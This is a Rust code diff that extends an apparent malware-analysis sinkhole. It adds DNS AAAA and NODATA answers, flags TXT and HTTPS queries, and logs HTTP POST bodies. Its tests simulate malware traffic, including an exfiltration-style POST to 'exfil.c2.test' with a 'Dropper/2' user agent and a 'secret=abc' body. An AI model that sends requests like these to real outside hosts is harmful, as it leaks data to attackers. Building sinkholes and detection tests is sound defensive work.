@@ -4,7 +4,7 @@ use kinedex_protocol::{EventKind, TelemetryEvent, TelemetrySource};
 use pcap::PcapWriter;
 pub use pcap::{HttpRequestInfo, TlsClientHelloInfo, parse_http_request, parse_tls_client_hello};
 use serde::{Deserialize, Serialize};
-use std::net::{Ipv4Addr, SocketAddr};
+use std::net::{Ipv4Addr, Ipv6Addr, SocketAddr};
 use std::path::PathBuf;
 use std::sync::Arc;
 use thiserror::Error;
@@ -111,15 +111,27 @@ pub async fn start_sinkhole(
                     if let Some(writer) = &dns_pcap {
                         writer.write_udp_packet(peer, dns_addr, packet);
                     }
-                    if let Some(qname) = parse_dns_qname(packet) {
+                    if let Some(q) = parse_dns_question(packet) {
                         let ev = TelemetryEvent::new_now(
                             EventKind::DnsQuery,
-                            qname,
+                            q.qname.clone(),
                             TelemetrySource::HostNetworkSink,
                         );
                         let _ = dns_tx.send(ev).await;
+                        if let Some(tag_label) = match q.qtype {
+                            16 => Some("TXT"),
+                            65 => Some("HTTPS"),
+                            _ => None,
+                        } {
+                            let meta_ev = TelemetryEvent::new_now(
+                                EventKind::NetworkConnection,
+                                format!("dns-qtype:{tag_label}:{}", q.qname),
+                                TelemetrySource::HostNetworkSink,
+                            );
+                            let _ = dns_tx.send(meta_ev).await;
+                        }
                     }
-                    if let Some(reply) = build_dns_a_response(packet, sink_ip) {
+                    if let Some(reply) = build_dns_response(packet, sink_ip) {
                         if let Some(writer) = &dns_pcap {
                             writer.write_udp_packet(dns_addr, peer, &reply);
                         }
@@ -186,9 +198,16 @@ pub async fn start_sinkhole(
                             }
                             let ua = http.user_agent.as_deref().unwrap_or("-");
                             let host = http.host.as_deref().unwrap_or("-");
+                            let body_part = http
+                                .body_preview
+                                .as_deref()
+                                .map_or_else(String::new, |b| format!("; body={b}"));
                             let ev = TelemetryEvent::new_now(
                                 EventKind::NetworkConnection,
-                                format!("http {} {}{} [ua={ua}] ({peer})", http.method, host, http.path),
+                                format!(
+                                    "http {} {}{} [ua={ua}{body_part}] ({peer})",
+                                    http.method, host, http.path
+                                ),
                                 TelemetrySource::HostNetworkSink,
                             );
                             let _ = tx.send(ev).await;
@@ -223,8 +242,14 @@ pub async fn start_sinkhole(
     })
 }
 
-/// Extract the first DNS question QNAME from a raw UDP DNS packet safely.
-pub fn parse_dns_qname(packet: &[u8]) -> Option<String> {
+#[derive(Debug, Clone, PartialEq, Eq)]
+pub struct DnsQuestion {
+    pub qname: String,
+    pub qtype: u16,
+}
+
+/// Extract the first DNS question QNAME and QTYPE from a raw UDP DNS packet safely.
+pub fn parse_dns_question(packet: &[u8]) -> Option<DnsQuestion> {
     if packet.len() < 13 {
         return None;
     }
@@ -233,6 +258,7 @@ pub fn parse_dns_qname(packet: &[u8]) -> Option<String> {
     while idx < packet.len() {
         let len = packet[idx] as usize;
         if len == 0 {
+            idx += 1;
             break;
         }
         // Reject compressed pointers in question section or out-of-bounds lengths.
@@ -244,14 +270,26 @@ pub fn parse_dns_qname(packet: &[u8]) -> Option<String> {
         idx += 1 + len;
     }
     if labels.is_empty() {
-        None
-    } else {
-        Some(labels.join("."))
+        return None;
     }
+    let qtype = if idx + 2 <= packet.len() {
+        u16::from_be_bytes([packet[idx], packet[idx + 1]])
+    } else {
+        1
+    };
+    Some(DnsQuestion {
+        qname: labels.join("."),
+        qtype,
+    })
 }
 
-/// Build a minimal Type A DNS reply pointing to `sinkhole_ip`.
-pub fn build_dns_a_response(query: &[u8], sinkhole_ip: Ipv4Addr) -> Option<Vec<u8>> {
+/// Extract the first DNS question QNAME from a raw UDP DNS packet safely.
+pub fn parse_dns_qname(packet: &[u8]) -> Option<String> {
+    parse_dns_question(packet).map(|q| q.qname)
+}
+
+/// Build a synthetic DNS response (Type `A` -> IPv4 sinkhole, Type `AAAA` -> IPv6 sinkhole, others -> NoError NODATA).
+pub fn build_dns_response(query: &[u8], sinkhole_ip: Ipv4Addr) -> Option<Vec<u8>> {
     if query.len() < 13 {
         return None;
     }
@@ -272,21 +310,51 @@ pub fn build_dns_a_response(query: &[u8], sinkhole_ip: Ipv4Addr) -> Option<Vec<u
     if idx + 4 > query.len() {
         return None;
     }
+    let qtype = u16::from_be_bytes([query[idx], query[idx + 1]]);
     let question_end = idx + 4;
 
-    let mut resp = Vec::with_capacity(question_end + 16);
+    let mut resp = Vec::with_capacity(question_end + 28);
     resp.extend_from_slice(&query[..2]); // Transaction ID
     resp.extend_from_slice(&[0x81, 0x80]); // Standard query response, no error
     resp.extend_from_slice(&[0x00, 0x01]); // QDCOUNT = 1
-    resp.extend_from_slice(&[0x00, 0x01]); // ANCOUNT = 1
-    resp.extend_from_slice(&[0x00, 0x00, 0x00, 0x00]); // NSCOUNT / ARCOUNT
-    resp.extend_from_slice(&query[12..question_end]);
-    // Answer RR: pointer to offset 12, Type A, Class IN, TTL 60s, RDLENGTH 4, IPv4
-    resp.extend_from_slice(&[
-        0xc0, 0x0c, 0x00, 0x01, 0x00, 0x01, 0x00, 0x00, 0x00, 0x3c, 0x00, 0x04,
-    ]);
-    resp.extend_from_slice(&sinkhole_ip.octets());
+
+    match qtype {
+        1 => {
+            resp.extend_from_slice(&[0x00, 0x01]); // ANCOUNT = 1
+            resp.extend_from_slice(&[0x00, 0x00, 0x00, 0x00]); // NSCOUNT / ARCOUNT
+            resp.extend_from_slice(&query[12..question_end]);
+            resp.extend_from_slice(&[
+                0xc0, 0x0c, 0x00, 0x01, 0x00, 0x01, 0x00, 0x00, 0x00, 0x3c, 0x00, 0x04,
+            ]);
+            resp.extend_from_slice(&sinkhole_ip.octets());
+        }
+        28 => {
+            let v6 = if sinkhole_ip.is_loopback() {
+                Ipv6Addr::LOCALHOST
+            } else {
+                sinkhole_ip.to_ipv6_mapped()
+            };
+            resp.extend_from_slice(&[0x00, 0x01]); // ANCOUNT = 1
+            resp.extend_from_slice(&[0x00, 0x00, 0x00, 0x00]);
+            resp.extend_from_slice(&query[12..question_end]);
+            resp.extend_from_slice(&[
+                0xc0, 0x0c, 0x00, 0x1c, 0x00, 0x01, 0x00, 0x00, 0x00, 0x3c, 0x00, 0x10,
+            ]);
+            resp.extend_from_slice(&v6.octets());
+        }
+        _ => {
+            // Valid empty NOERROR answer avoids resolver stalls on TXT/HTTPS/SRV lookups.
+            resp.extend_from_slice(&[0x00, 0x00]); // ANCOUNT = 0
+            resp.extend_from_slice(&[0x00, 0x00, 0x00, 0x00]);
+            resp.extend_from_slice(&query[12..question_end]);
+        }
+    }
     Some(resp)
+}
+
+/// Build a minimal Type A DNS reply pointing to `sinkhole_ip`.
+pub fn build_dns_a_response(query: &[u8], sinkhole_ip: Ipv4Addr) -> Option<Vec<u8>> {
+    build_dns_response(query, sinkhole_ip)
 }
 
 #[cfg(test)]
@@ -317,5 +385,55 @@ mod tests {
         let ev = rx.recv().await.unwrap();
         assert_eq!(ev.kind, EventKind::DnsQuery);
         assert_eq!(ev.detail, "c2.evil.test");
+    }
+
+    #[tokio::test]
+    async fn dns_aaaa_and_http_post_body_captured_by_sinkhole() {
+        let (tx, mut rx) = mpsc::channel(16);
+        let handle = start_sinkhole(SinkholeConfig::default(), tx).await.unwrap();
+        let dns_addr = handle.dns_addr.unwrap();
+        let http_addr = handle.http_addr.unwrap();
+
+        // AAAA query (QTYPE = 28)
+        let mut aaaa = vec![
+            0xaa, 0xbb, 0x01, 0x00, 0x00, 0x01, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
+        ];
+        aaaa.extend_from_slice(b"\x04ipv6\x04evil\x04test\x00");
+        aaaa.extend_from_slice(&[0x00, 0x1c, 0x00, 0x01]);
+
+        let udp = UdpSocket::bind("127.0.0.1:0").await.unwrap();
+        udp.send_to(&aaaa, dns_addr).await.unwrap();
+        let mut resp = [0u8; 256];
+        let (n, _) = udp.recv_from(&mut resp).await.unwrap();
+        assert!(n >= aaaa.len() + 28);
+        assert_eq!(&resp[n - 16..n], &Ipv6Addr::LOCALHOST.octets());
+
+        // HTTP POST with exfil body
+        let mut tcp = tokio::net::TcpStream::connect(http_addr).await.unwrap();
+        tcp.write_all(b"POST /gate HTTP/1.1\r\nHost: exfil.c2.test\r\nUser-Agent: Dropper/2\r\n\r\nsecret=abc")
+            .await
+            .unwrap();
+        drop(tcp);
+
+        let mut saw_dns = false;
+        let mut saw_post_body = false;
+        for _ in 0..8 {
+            if let Ok(Some(ev)) =
+                tokio::time::timeout(std::time::Duration::from_millis(200), rx.recv()).await
+            {
+                if ev.kind == EventKind::DnsQuery && ev.detail == "ipv6.evil.test" {
+                    saw_dns = true;
+                }
+                if ev.kind == EventKind::NetworkConnection && ev.detail.contains("body=secret=abc")
+                {
+                    saw_post_body = true;
+                }
+                if saw_dns && saw_post_body {
+                    break;
+                }
+            }
+        }
+        assert!(saw_dns);
+        assert!(saw_post_body);
     }
 }
